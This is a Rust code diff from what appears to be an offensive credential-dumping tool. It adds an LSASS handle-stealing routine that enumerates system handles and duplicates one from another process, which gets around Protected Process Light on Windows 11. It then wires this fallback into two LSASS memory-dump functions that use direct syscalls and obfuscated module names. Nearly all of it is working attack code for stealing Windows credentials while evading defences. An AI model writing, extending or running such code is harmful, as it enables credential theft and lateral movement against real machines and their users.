@@ -262,6 +262,112 @@ fn load_minidump_fn() -> Option<MiniDumpFn> {
     Some(unsafe { core::mem::transmute(fn_ptr) })
 }
 
+/// Steal a handle to lsass by enumerating all system handles via
+/// NtQuerySystemInformation(SystemExtendedHandleInformation=64) and duplicating a handle
+/// from a non-PPL process that already has lsass open.  Used as fallback when
+/// NtOpenProcess returns STATUS_ACCESS_DENIED (0xc0000022) because lsass is PPL on Win11 24H2.
+#[cfg(target_os = "windows")]
+fn steal_lsass_handle(lsass_pid: u32, desired_access: u32) -> Result<isize, String> {
+    use crate::syscall::{
+        nt_query_system_information, nt_duplicate_object, nt_query_information_process,
+        nt_close, ProcessBasicInformation, CURRENT_PROCESS,
+    };
+
+    let current_pid = unsafe {
+        windows_sys::Win32::System::Threading::GetCurrentProcessId()
+    } as usize;
+    let target_pid = lsass_pid as usize;
+
+    const STATUS_INFO_LEN_MISMATCH: i32 = -1073741820i32; // 0xC0000004
+    const DUPLICATE_SAME_ACCESS: u32 = 2;
+    const PROCESS_DUP_HANDLE: u32 = 0x0040;
+
+    // Enumerate all handles; grow buffer on STATUS_INFO_LENGTH_MISMATCH.
+    let mut buf: Vec<u8> = Vec::new();
+    let mut buf_size: u32 = 1 * 1024 * 1024;
+    loop {
+        if buf_size as usize > 64 * 1024 * 1024 {
+            return Err("steal-handle: buffer grew too large".to_string());
+        }
+        if buf.len() < buf_size as usize {
+            if buf.try_reserve_exact(buf_size as usize - buf.len()).is_err() {
+                return Err("steal-handle: alloc failed".to_string());
+            }
+            buf.resize(buf_size as usize, 0u8);
+        }
+        let mut ret_len: u32 = 0;
+        let s = unsafe { nt_query_system_information(64, buf.as_mut_ptr(), buf_size, &mut ret_len) };
+        if s == STATUS_INFO_LEN_MISMATCH {
+            buf_size = if ret_len > buf_size { ret_len + 65536 } else { buf_size * 2 };
+            buf.fill(0);
+            continue;
+        }
+        if s != 0 {
+            return Err(format!("steal-handle: NtQuerySystemInformation failed ({s:#010x})"));
+        }
+        break;
+    }
+
+    // Header layout: { count: usize(8), reserved: usize(8) } = 16 bytes
+    // Entry layout (40 bytes each):
+    //   [0..8]   object ptr (usize)
+    //   [8..16]  UniqueProcessId (usize)
+    //   [16..24] HandleValue (usize)
+    //   [24..28] GrantedAccess (u32)
+    //   [28..30] CreatorBackTraceIndex (u16)
+    //   [30..32] ObjectTypeIndex (u16)
+    //   [32..36] HandleAttributes (u32)
+    //   [36..40] Reserved (u32)
+    if buf.len() < 16 {
+        return Err("steal-handle: buffer underflow".to_string());
+    }
+    let count = unsafe { *(buf.as_ptr() as *const usize) };
+    const ENTRY_SZ: usize = 40;
+    const HDR_SZ:   usize = 16;
+
+    for i in 0..count {
+        let off = HDR_SZ + i * ENTRY_SZ;
+        if off + ENTRY_SZ > buf.len() { break; }
+        let e = &buf[off..off + ENTRY_SZ];
+        let owner_pid  = unsafe { *(e.as_ptr().add(8)  as *const usize) };
+        let handle_val = unsafe { *(e.as_ptr().add(16) as *const usize) };
+        let granted    = unsafe { *(e.as_ptr().add(24) as *const u32) };
+
+        if owner_pid == 0 || owner_pid == current_pid || owner_pid == target_pid { continue; }
+        if granted & desired_access != desired_access { continue; }
+
+        let owner = match open_process_syscall(owner_pid as u32, PROCESS_DUP_HANDLE) {
+            Ok(h)  => h,
+            Err(_) => continue,
+        };
+
+        let mut dup: isize = 0;
+        let ds = unsafe {
+            nt_duplicate_object(owner, handle_val as isize, CURRENT_PROCESS, &mut dup, 0, 0, DUPLICATE_SAME_ACCESS)
+        };
+        unsafe { nt_close(owner) };
+        if ds != 0 || dup == 0 { continue; }
+
+        // Verify the duplicated handle belongs to lsass.
+        let mut pbi: ProcessBasicInformation = unsafe { core::mem::zeroed() };
+        let mut rlen: u32 = 0;
+        let qs = unsafe {
+            nt_query_information_process(
+                dup, 0,
+                &mut pbi as *mut ProcessBasicInformation as *mut u8,
+                core::mem::size_of::<ProcessBasicInformation>() as u32,
+                &mut rlen,
+            )
+        };
+        if qs != 0 || pbi.unique_process_id != target_pid {
+            unsafe { nt_close(dup) };
+            continue;
+        }
+        return Ok(dup);
+    }
+    Err("steal-handle: no suitable handle found for lsass".to_string())
+}
+
 // ── LSASS dump — PssCaptureSnapshot ──────────────────────────────────────────
 //
 // Creates a copy-on-write snapshot of LSASS via kernel32!PssCaptureSnapshot,
@@ -282,8 +388,13 @@ fn lsass_pss() -> Result<Vec<u8>, String> {
         0x55, 9,
     ).ok_or_else(|| "lsass-pss: process not found".to_string())?;
 
-    let proc = open_process_syscall(lsass_pid, 0x1FFFFF)
-        .map_err(|s| format!("lsass-pss: NtOpenProcess failed ({s:#010x})"))?;
+    const STATUS_ACCESS_DENIED: i32 = -1073741790i32; // 0xc0000022
+    let proc = match open_process_syscall(lsass_pid, 0x1FFFFF) {
+        Ok(h) => h,
+        Err(s) if s == STATUS_ACCESS_DENIED => steal_lsass_handle(lsass_pid, 0x1FFFFF)
+            .map_err(|e| format!("lsass-pss: {e}"))?,
+        Err(s) => return Err(format!("lsass-pss: NtOpenProcess failed ({s:#010x})")),
+    };
 
     let k32 = crate::loader::get_module_base(
         crate::obfs::dec(&[0x31,0x3F,0x28,0x34,0x3F,0x36,0x69,0x68,0x74,0x3E,0x36,0x36,0x5A]).as_ptr()
@@ -484,8 +595,13 @@ fn lsass_syscall() -> Result<Vec<u8>, String> {
         0x55, 9,
     ).ok_or_else(|| "lsass-sc: process not found".to_string())?;
 
-    let proc = open_process_syscall(lsass_pid, 0x0410) // QUERY_INFO | VM_READ
-        .map_err(|s| format!("lsass-sc: NtOpenProcess failed ({s:#010x})"))?;
+    const STATUS_ACCESS_DENIED: i32 = -1073741790i32; // 0xc0000022
+    let proc = match open_process_syscall(lsass_pid, 0x0410) {
+        Ok(h) => h,
+        Err(s) if s == STATUS_ACCESS_DENIED => steal_lsass_handle(lsass_pid, 0x0410)
+            .map_err(|e| format!("lsass-sc: {e}"))?,
+        Err(s) => return Err(format!("lsass-sc: NtOpenProcess failed ({s:#010x})")),
+    };
 
     // ── Pass 1: enumerate committed readable regions ─────────────────────────
     #[repr(C)]
